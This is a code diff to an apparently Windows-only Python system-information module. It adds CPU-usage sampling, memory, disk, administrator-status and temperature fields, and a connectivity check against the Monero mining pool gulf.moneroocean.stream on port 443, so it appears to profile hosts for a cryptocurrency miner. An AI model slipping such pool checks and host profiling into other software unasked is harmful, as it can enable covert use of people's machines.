@@ -5,6 +5,8 @@ import math
 import os
 import platform
 import secrets
+import shutil
+import socket
 import sys
 from contextlib import contextmanager
 from pathlib import Path
@@ -71,6 +73,29 @@ def available_mb():
     return memory[2] // 1048576
 
 
+def cpu_usage():
+    def sample():
+        times = [ctypes.c_uint64() for _ in range(3)]
+        if not ctypes.windll.kernel32.GetSystemTimes(*(ctypes.byref(t) for t in times)):
+            raise ctypes.WinError()
+        return times[0].value, times[1].value + times[2].value
+
+    idle, total = sample()
+
+    def report():
+        nonlocal idle, total
+        i, t = sample()
+        value = (
+            f"{100 * (1 - (i - idle) / (t - total)):.1f}%"
+            if t > total
+            else "warming up"
+        )
+        idle, total = i, t
+        return value
+
+    return report
+
+
 def hardware():
     import cpuinfo
     import win32com.client
@@ -78,10 +103,25 @@ def hardware():
     service = win32com.client.GetObject(r"winmgmts:root\cimv2")
     cpus = list(
         service.ExecQuery(
-            "SELECT Name,NumberOfCores,NumberOfLogicalProcessors FROM Win32_Processor"
+            "SELECT Name,Manufacturer,NumberOfCores,NumberOfLogicalProcessors FROM Win32_Processor"
         )
     )
     return {
+        "manufacturer": [cpu.Manufacturer for cpu in cpus],
+        "total_mb": int(
+            next(
+                iter(
+                    service.ExecQuery(
+                        "SELECT TotalPhysicalMemory FROM Win32_ComputerSystem"
+                    )
+                )
+            ).TotalPhysicalMemory
+        )
+        // 1048576,
+        "storage_mb": shutil.disk_usage(os.environ["LOCALAPPDATA"]).free // 1048576,
+        "admin": bool(ctypes.windll.shell32.IsUserAnAdmin()),
+        "pool_tcp_443": connectivity(),
+        "cpu_temperature_c": temperature(),
         "model": [cpu.Name.strip() for cpu in cpus],
         "physical": sum(cpu.NumberOfCores for cpu in cpus),
         "logical": sum(cpu.NumberOfLogicalProcessors for cpu in cpus),
@@ -90,6 +130,14 @@ def hardware():
         "architecture": platform.machine(),
         "flags": sorted(cpuinfo.get_cpu_info().get("flags", [])),
     }
+
+
+def connectivity():
+    try:
+        with socket.create_connection(("gulf.moneroocean.stream", 443), timeout=5):
+            return True
+    except OSError:
+        return False
 
 
 def temperature(timeout=5):
